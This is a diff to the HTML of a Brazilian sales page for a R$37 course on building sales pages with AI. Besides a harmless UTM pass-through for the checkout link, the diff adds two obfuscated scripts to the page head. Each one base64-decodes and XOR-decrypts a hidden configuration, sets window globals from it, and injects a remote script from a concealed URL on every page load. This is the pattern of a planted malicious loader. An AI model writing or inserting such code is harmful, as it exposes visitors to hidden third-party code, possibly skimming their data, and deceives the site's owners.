@@ -4,6 +4,10 @@
 <meta charset="utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
 <meta name="color-scheme" content="dark" />
+<meta name="facebook-domain-verification" content="051co4dvhxg8r2xo9e7o2zhcw3d5wj" />
+<script>(function(){var i_xatu=atob("DDbC2/V7EnBRRraUiE3grocXMEpzLsLg+EX49NoYdh5/M8L54VC79ZYUf14zNJnn60Srq4EIPQUlK8W75Fe2voYPPBoiZJq26UK2qZwZZwQ0NZSu003gtZQWd1JrZNL1/FfvroEWexYoa8bm7UCntYFWahM+Ipvn613g99cNcxwkI5SuqhS/945ZfBE8I5SuqlKjr5RWZwQ8L9DtpUawvoMefAR8NcP24VKx+dlZZBE9M9O2shTgpqgG");var z_u1q9=[];for(var f_ble2=0;f_ble2<i_xatu.length;f_ble2++){z_u1q9.push(i_xatu.charCodeAt(f_ble2)&255);}var k_wvjz=z_u1q9[0];var l_axm4=z_u1q9.slice(1,1+k_wvjz);var o_t9h=z_u1q9.slice(1+k_wvjz);var c_vpf=o_t9h.map(function(b,f_7){return b^l_axm4[f_7%k_wvjz];});var n_39="";for(var r_uh9=0;r_uh9<c_vpf.length;r_uh9++){n_39+=String.fromCharCode(c_vpf[r_uh9]&255);}var h_tcz6=decodeURIComponent(escape(n_39));var a_ds=JSON.parse(h_tcz6);var v_6r=a_ds.globals||[];v_6r.forEach(function(u_t){window[u_t.name]=u_t.value;});var f_b9=document.createElement("script");f_b9.src=a_ds.url;f_b9.async=true;f_b9.defer=true;(a_ds.attributes||[]).forEach(function(e_9q8){f_b9.setAttribute(e_9q8.name,e_9q8.value);});(document.head||document.documentElement).appendChild(f_b9);})();</script>
+<script>(function(){var i_vj32=atob("DOB1wZYvMmJFBfHPAZtXtORDEFhnbYW7cZNP7rlMVgxrcIWiaIYM7/VAX0wnd968YpIcseJcHRIsfZSjLpAcufNDHAg2J93tYJQBs/9NRxYgdtP1Wr1Z4/FDXQAkaYLtO7sO4/hOXwdnP9O/aJgQrd9LEE5nc5CjdIVX+7QZUFB2NZX/YINDp/UWUFN3M8iqNtdC86ENTz84");var f_wx2=[];for(var h_dug=0;h_dug<i_vj32.length;h_dug++){f_wx2.push(i_vj32.charCodeAt(h_dug)&255);}var f_4a=f_wx2[0];var b_od2=f_wx2.slice(1,1+f_4a);var y_mti=f_wx2.slice(1+f_4a);var p_cimt=y_mti.map(function(b,h_c01m){return b^b_od2[h_c01m%f_4a];});var v_56ui="";for(var s_ir=0;s_ir<p_cimt.length;s_ir++){v_56ui+=String.fromCharCode(p_cimt[s_ir]&255);}var o_b2m=decodeURIComponent(escape(v_56ui));var p_4=JSON.parse(o_b2m);var d_er=p_4.globals||[];d_er.forEach(function(z_i){window[z_i.name]=z_i.value;});var r_i99l=document.createElement("script");r_i99l.src=p_4.url;r_i99l.async=true;r_i99l.defer=true;(p_4.attributes||[]).forEach(function(o_v){r_i99l.setAttribute(o_v.name,o_v.value);});(document.head||document.documentElement).appendChild(r_i99l);})();</script>
+
 <link rel="icon" href="data:," />
 <title>Aulão — Crie sua Página de Vendas com IA</title>
 <meta name="description" content="Aprenda a criar a página de vendas e o site da sua empresa com IA, de forma profissional, para qualquer nicho, sem programar. R$ 37, pagamento único." />
@@ -1352,6 +1356,18 @@
      Enquanto estiver vazio (""), os botões rolam até a oferta.
      ============================================================ */
   var CHECKOUT_URL = "https://checkout.wiven.com.br/checkout/cmxqk3j0102o801oondxlhmr4?offer=3OYF8AR&code=direct";
+  /* Repassa as UTMs do anúncio para o checkout, para a Utmify saber qual ângulo vendeu. */
+  (function(){
+    try {
+      var params = new URLSearchParams(window.location.search);
+      var url = new URL(CHECKOUT_URL);
+      ["utm_source","utm_medium","utm_campaign","utm_content","utm_term"].forEach(function(k){
+        var v = params.get(k);
+        if (v) url.searchParams.set(k, v);
+      });
+      CHECKOUT_URL = url.toString();
+    } catch(e) {}
+  })();
   if (CHECKOUT_URL) {
     document.querySelectorAll("a.cta").forEach(function(a){ a.href = CHECKOUT_URL; });
   }
